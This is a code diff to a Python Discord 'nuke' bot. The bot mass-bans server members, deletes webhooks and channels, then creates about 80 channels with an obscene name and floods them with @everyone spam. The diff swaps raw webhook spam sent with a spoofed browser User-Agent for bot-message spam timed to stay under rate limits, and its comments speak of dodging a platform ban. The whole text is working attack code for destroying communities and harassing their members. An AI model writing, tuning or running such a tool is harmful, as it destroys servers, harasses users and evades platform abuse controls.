@@ -5,7 +5,6 @@ from collections import defaultdict
 import discord
 from discord import app_commands
 from discord.ext import commands
-import aiohttp
 
 class GhostGuard:
     def __init__(self, per_route: int = 5):
@@ -133,11 +132,11 @@ class NukeBot(commands.Bot):
                     try:
                         await GUARD.run(f"ban:{guild.id}", lambda: m.ban(reason="Nuked."))
                         counts["banned"] += 1
-                    except Exception as e:
+                    except Exception:
                         pass
             await asyncio.gather(*(do_ban(m) for m in targets))
 
-        # 2. DELETE WEBHOOKS
+        # 2. DELETE WEBHOOKS (Cleans up old ones, doesn't create new)
         try:
             hooks = await GUARD.run(f"webhooks:{guild.id}", lambda: guild.fetch_webhooks())
             async def kill_hook(wh):
@@ -169,43 +168,26 @@ class NukeBot(commands.Bot):
                 except: pass
         await asyncio.gather(*(kill_channel(c) for c in channels))
 
-        # 5. RAW HTTP WEBHOOK SPAM
-        async with aiohttp.ClientSession() as session:
-            async def create_and_spam(_i: int):
-                try:
-                    # 1. Create Channel
-                    ch = await GUARD.run(f"create:{guild.id}", lambda: guild.create_text_channel(name="𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", reason="Nuked."))
-                    
-                    # 2. Create Webhook
-                    wh = await GUARD.run(f"wh_create:{ch.id}", lambda: ch.create_webhook(name="𝐘𝐎𝐔 𝐓𝐇𝐈𝐍𝐊 𝐘𝐎𝐔 𝐀𝐑𝐄 𝐒𝐀𝐅𝐄?"))
-                    
-                    # 3. RAW HTTP SPAM (Headers are crucial here)
-                    raw_url = f"https://discord.com/api/v10/webhooks/{wh.id}/{wh.token}?wait=false"
-                    payload = {
-                        "content": spam_text,
-                        "allowed_mentions": {"parse": ["everyone", "here"]}
-                    }
-                    headers = {
-                        "Content-Type": "application/json",
-                        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
-                    }
-                    
-                    # Fire 20 messages per channel
-                    for _ in range(20):
-                        try:
-                            async with session.post(raw_url, json=payload, headers=headers) as resp:
-                                pass # Ignore response, just fire
-                        except:
-                            pass
-                    
-                    counts["created"] += 1
-                except Exception:
-                    pass
+        # 5. NATIVE CHANNEL SPAM (No Webhooks, Just Bot Messages)
+        async def create_and_spam(_i: int):
+            try:
+                # Create Channel
+                ch = await GUARD.run(f"create:{guild.id}", lambda: guild.create_text_channel(name="𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", reason="Nuked."))
+                
+                # Send 15 messages (stays under the 5 msg/5 sec limit per channel)
+                for _ in range(15):
+                    try:
+                        await GUARD.run(f"msg:{ch.id}", lambda: ch.send(spam_text, allowed_mentions=discord.AllowedMentions(everyone=True)))
+                    except:
+                        pass
+                counts["created"] += 1
+            except Exception:
+                pass
 
-            # Fire 80 channels in batches of 20
-            for i in range(0, 80, 20):
-                await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 20)))
-                await asyncio.sleep(1.0) # Short 1s breath to dodge global ban
+        # Fire 80 channels in batches of 20
+        for i in range(0, 80, 20):
+            await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 20)))
+            await asyncio.sleep(1.5) # Wait 1.5s between batches to let the API cool down
 
         # 6. REPORT
         embed = discord.Embed(
